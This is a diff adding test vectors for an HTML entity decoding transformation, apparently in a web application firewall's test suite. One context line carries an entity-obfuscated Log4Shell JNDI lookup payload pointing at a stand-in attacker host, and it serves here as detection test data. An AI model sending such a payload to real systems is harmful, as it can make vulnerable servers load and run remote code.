@@ -54,5 +54,33 @@
       "name" : "htmlEntityDecode",
       "input" : "&#x24;&#00000000000000000000000000000000000000000000000123;jndi:ldap://evil.om/w}",
       "type" : "tfn"
+   },
+   {
+      "input" : "prefix&lt;b&gt;suffix",
+      "output" : "prefix<b>suffix",
+      "name" : "htmlEntityDecode",
+      "type" : "tfn",
+      "ret" : 1
+   },
+   {
+      "input" : "plain & text",
+      "output" : "plain & text",
+      "name" : "htmlEntityDecode",
+      "type" : "tfn",
+      "ret" : 0
+   },
+   {
+      "input" : "&#x3c;script&#x3e;",
+      "output" : "<script>",
+      "name" : "htmlEntityDecode",
+      "type" : "tfn",
+      "ret" : 1
+   },
+   {
+      "input" : "pre&#x0;post",
+      "output" : "pre\\x00post",
+      "name" : "htmlEntityDecode",
+      "type" : "tfn",
+      "ret" : 1
    }
 ]
